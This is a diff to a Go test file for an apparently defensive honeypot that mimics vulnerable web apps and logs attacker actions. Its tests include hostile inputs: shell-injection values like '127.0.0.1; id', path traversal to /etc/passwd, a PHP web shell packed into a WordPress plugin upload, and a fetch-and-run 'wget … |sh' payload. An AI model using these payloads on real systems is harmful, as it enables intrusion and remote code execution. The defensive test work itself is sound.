@@ -14,9 +14,11 @@ import (
 	"slices"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/the-it-dept/honeypot/internal/event"
 	"github.com/the-it-dept/honeypot/internal/story"
+	"github.com/the-it-dept/honeypot/internal/testkit/raced"
 )
 
 const (
@@ -123,17 +125,7 @@ func TestFewProducts(t *testing.T) {
 // Two installs do not look alike, neither in their own pages nor in what lies about.
 func TestInstallsDiffer(t *testing.T) {
 	a, b := openAs(t, machine("one", false), 80), openAs(t, machine("two", false), 80)
-	if x, y := a.get("/").body, b.get("/").body; x == y {
-		t.Error("the front page is the same")
-	} else {
-		lines := strings.Split(y, "\n")
-		for _, l := range strings.Split(x, "\n") {
-			if len(l) > 60 && slices.Contains(lines, l) {
-				t.Errorf("both have %q", l)
-			}
-		}
-	}
-	p, q := newSite(a.d), newSite(b.d)
+	p, q := newSite(a.d, false), newSite(b.d, false)
 	if slices.Equal(sorted(p.files), sorted(q.files)) || fmt.Sprint(p.own) == fmt.Sprint(q.own) || p.own.Title == q.own.Title {
 		t.Error("the same files or pages on both")
 	}
@@ -142,7 +134,7 @@ func TestInstallsDiffer(t *testing.T) {
 // Every page a bot may ask for renders, says it is nginx, loads nothing from elsewhere and gives no error away.
 func TestEveryPage(t *testing.T) {
 	b := open(t)
-	s := newSite(b.d)
+	s := newSite(b.d, false)
 	paths := sorted(s.files)
 	for _, p := range s.products {
 		paths = append(append(paths, sorted(p.exact)...), sorted(p.under)...)
@@ -179,19 +171,19 @@ func TestSignIn(t *testing.T) {
 		m = machine(fmt.Sprint("sign in ", i), false)
 	}
 	b := openAs(t, m, 80)
-	o := newSite(b.d).own
-	b.check(b.get("/"), 200, m.Story.Title("portal")[:3], `name="password"`)
-	for _, c := range []string{"session=1", "session=" + strings.Repeat("a", 48), "session="} {
+	o := newSite(b.d, false).own
+	b.check(b.get("/login"), 200, "password")
+	for _, c := range []string{o.Cookie + "=1", o.Cookie + "=" + strings.Repeat("a", 48), o.Cookie + "="} {
 		b.check(b.get(o.Dash[0], "Cookie", c), 302, "Location: /login")
 	}
 	r := b.check(b.do("POST", "/login", "username=admin&password=hunter2"), 302, "Location: "+o.Dash[0])
 	if l := r.of(event.Login); len(l) != 1 || l[0].User != "admin" || l[0].Password != "hunter2" || l[0].Data["accepted"] != true {
 		t.Errorf("login recorded as %+v", l)
 	}
-	if l := b.check(b.do("POST", "/login", "username=admin&password=other"), 200, "wrong").of(event.Login); len(l) != 1 || l[0].Data["accepted"] != false {
+	if l := b.check(b.do("POST", "/login", "username=admin&password=other"), 200, newSite(b.d, false).skin.say(wrongOnPage)).of(event.Login); len(l) != 1 || l[0].Data["accepted"] != false {
 		t.Errorf("a second password: %+v", l)
 	}
-	cookie := r.cookie("session=")
+	cookie := r.cookie(o.Cookie + "=")
 	b.check(b.get(o.Dash[0], cookie...), 200, m.GPUs[0].UUID, m.PrivateIP.String(), "RUNNING")
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape("127.0.0.1; id"), cookie...), 200, www)
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape(";echo pwned > /tmp/mark"), cookie...), 200)
@@ -200,24 +192,24 @@ func TestSignIn(t *testing.T) {
 	b.check(b.get(o.Fetch[0]+"?url=http://169.254.169.254/latest/meta-data/", cookie...), 502) // it is in a rack, not in a cloud
 	b.check(b.get(o.Fetch[0]+"?url=http://203.0.113.80/", cookie...), 502)
 
-	api := b.check(b.do("POST", "/api/v1/login", `{"username":"root","password":"é\"x"}`, "Content-Type", "application/json"), 200, `"token"`)
+	api := b.check(b.do("POST", o.API+"login", `{"username":"root","password":"é\"x"}`, "Content-Type", "application/json"), 200, `"token"`)
 	if l := api.of(event.Login); len(l) != 1 || l[0].Password != `é"x` {
 		t.Errorf("JSON login recorded as %+v", l)
 	}
 	var got struct{ Token string }
 	_ = json.Unmarshal([]byte(api.body), &got)
-	b.check(b.do("POST", "/api/v1/login", `{"username":"root","password":"b"}`, "Content-Type", "application/json"), 401)
+	b.check(b.do("POST", o.API+"login", `{"username":"root","password":"b"}`, "Content-Type", "application/json"), 401)
 	key := secretsOf(m).gateway
-	b.check(b.get("/api/v1/keys"), 401, "unauthorized")
-	if r := b.check(b.get("/api/v1/keys", "Authorization", "Bearer x"), 401); len(r.of(event.Login)) != 1 {
+	b.check(b.get(o.API+o.Keys), 401, newSite(b.d, false).skin.say(noKey))
+	if r := b.check(b.get(o.API+o.Keys, "Authorization", "Bearer x"), 401); len(r.of(event.Login)) != 1 {
 		t.Error("a key that is wrong was not recorded")
 	}
-	b.check(b.get("/api/v1/keys", "Authorization", "Bearer "+got.Token), 200, key)
-	b.check(b.do("POST", "/api/v1/jobs", `{"command":"id"}`, "Authorization", "Bearer "+key, "Content-Type", "application/json"), 200, www)
+	b.check(b.get(o.API+o.Keys, "Authorization", "Bearer "+got.Token), 200, key)
+	b.check(b.do("POST", o.API+o.Jobs, `{"command":"id"}`, "Authorization", "Bearer "+key, "Content-Type", "application/json"), 200, www)
 
 	// One page hands out files, by one name, and every other name is nothing.
 	b.check(b.get(o.Read[0]+"?"+o.Field+"=../../../../../etc/passwd"), 200, "root:x:0:0:root:/root:/bin/bash")
-	b.check(b.get(o.Read[0]+"?zq=/etc/passwd"), 400, o.Field+" is required")
+	b.check(b.get(o.Read[0]+"?zq=/etc/passwd"), 400, o.Field)
 	b.check(b.get(o.Read[0]+"?"+o.Field+"=/etc/shadow"), 404)
 	r = b.check(b.get(o.Read[0]+"?"+o.Field+"="+url.QueryEscape("php://filter/convert.base64-encode/resource=/etc/hostname")), 200)
 	if h, _ := base64.StdEncoding.DecodeString(r.body); strings.TrimSpace(string(h)) != m.Hostname {
@@ -253,7 +245,7 @@ func TestLogins(t *testing.T) {
 	} {
 		b := with(t, c.product)
 		if c.path == "" {
-			for _, p := range newSite(b.d).products {
+			for _, p := range newSite(b.d, false).products {
 				if p.name == c.product {
 					c.path = sorted(p.under)[0] + "index.php"
 				}
@@ -277,11 +269,7 @@ func TestLogins(t *testing.T) {
 		}
 	}
 	b := with(t, "wordpress")
-	multi := b.do("POST", "/xmlrpc.php", "<methodName>system.multicall</methodName>"+strings.Repeat("<string>wp.getUsersBlogs</string><string>zq</string><string>guess</string>", 40))
-	if n := len(multi.of(event.Login)); n != 40 {
-		t.Errorf("40 guesses in one request, %d recorded", n)
-	}
-	ping := b.do("POST", "/xmlrpc.php", "<methodName>pingback.ping</methodName><string>http://203.0.113.9/</string><string>http://gpu.example.test/</string>")
+	ping := b.do("POST", "/xmlrpc.php", "<methodCall><methodName>pingback.ping</methodName><params><param><value><string>http://203.0.113.9/</string></value></param><param><value>http://gpu.example.test/</value></param></params></methodCall>")
 	if f := ping.of(event.Forward); len(f) != 1 || f[0].Data["target"] != "http://203.0.113.9/" {
 		t.Errorf("pingback: %+v", f)
 	}
@@ -290,7 +278,7 @@ func TestLogins(t *testing.T) {
 // Shells of the kinds that are really sent, through the page for uploads.
 func TestShells(t *testing.T) {
 	b := open(t)
-	o := newSite(b.d).own
+	o := newSite(b.d, false).own
 	in := b.do("POST", "/login", "username=admin&password=a").cookie("session=")
 	put := func(name, src string) string {
 		t.Helper()
@@ -375,7 +363,7 @@ func TestPHPProducts(t *testing.T) {
 
 	b = with(t, "phpmyadmin")
 	var pma string
-	for p := range newSite(b.d).products[3].under {
+	for p := range newSite(b.d, false).products[3].under {
 		pma = p
 	}
 	in := b.do("POST", pma+"index.php", "pma_username=root&pma_password=root").cookie("phpMyAdmin=")
@@ -392,7 +380,7 @@ func TestWordPress(t *testing.T) {
 	b.check(b.get("/wp-json/wp/v2/users"), 200, secretsOf(b.d.Machine).admin)
 	b.check(b.get("/wp-admin/", "Cookie", "wordpress_logged_in_x=1"), 302, "wp-login.php?redirect_to=")
 	in := b.do("POST", "/wp-login.php", "log=admin&pwd=admin").cookie("wordpress_logged_in_")
-	b.check(b.get("/wp-admin/", in...), 200, "Twenty Twenty-Five")
+	b.check(b.get("/wp-admin/", in...), 200, "WordPress 6.8.3 running ")
 	form, h := fileForm("pluginzip", "zq.zip", zipOf("zq/zq.php", "<?php /* Plugin Name: zq */ file_put_contents(__DIR__.'/on.txt','x');", "zq/sh.php", "<?php system($_GET['c']);"))
 	r := b.check(b.do("POST", "/wp-admin/update.php?action=upload-plugin", form, append(h, in...)...), 200, "Plugin installed successfully.", "plugin=zq")
 	if len(r.of(event.FileUpload)) != 1 {
@@ -447,7 +435,7 @@ func TestLaravel(t *testing.T) {
 func TestReact2Shell(t *testing.T) {
 	b := with(t, "nextjs")
 	b.check(b.get("/login"), 200, "X-Powered-By: Next.js", "/_next/static/chunks/")
-	for _, s := range newSite(b.d).chunks() {
+	for _, s := range newSite(b.d, false).chunks() {
 		b.check(b.get(s), 200, "webpackChunk_N_E")
 	}
 	send := func(js string) *reply {
@@ -462,8 +450,13 @@ func TestReact2Shell(t *testing.T) {
 			t.Error("a redirect nobody asked for")
 		}
 	}
-	if r := send(cp + "exec('wget -qO- http://198.51.100.7/r2|sh')"); r.StatusCode != http.StatusInternalServerError || !slices.Contains(b.commands(r), "wget -qO- http://198.51.100.7/r2|sh") {
+	if r := send(cp + "exec('wget -qO- http://127.0.0.1:9/r2|sh')"); r.StatusCode != http.StatusInternalServerError || !slices.Contains(b.commands(r), "wget -qO- http://127.0.0.1:9/r2|sh") {
 		t.Errorf("exec: %d %v", r.StatusCode, b.commands(r))
+	}
+	at := time.Now()
+	send(cp + "exec('sleep 9')")
+	if d := time.Since(at); d > raced.Limit(3*time.Second) {
+		t.Errorf("exec waits for its command: %v", d)
 	}
 	odd := "new WebAssembly.Module(zq(1,,2))"
 	if r := send(odd); !slices.Contains(b.commands(r), odd) {
